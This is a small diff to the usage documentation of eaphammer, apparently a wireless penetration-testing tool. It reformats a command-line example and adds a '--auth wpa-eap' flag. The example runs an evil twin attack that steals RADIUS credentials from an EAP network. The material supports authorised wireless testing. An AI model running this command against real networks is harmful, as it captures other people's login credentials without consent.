@@ -2,5 +2,10 @@ _Note: you will need to generate a certificate in order to perform this attack. 
 
 To steal RADIUS credentials by executing an evil twin attack against an EAP network, use the `--creds` flag as shown below.
 ```
-./eaphammer --bssid 1C:7E:E5:97:79:B1 --essid Example --channel 2 --interface wlan0 --creds
+./eaphammer --bssid 1C:7E:E5:97:79:B1 \
+ --essid Example \
+ --channel 2 \
+ --interface wlan0 \
+ --auth wpa-eap \
+ --creds
 ```
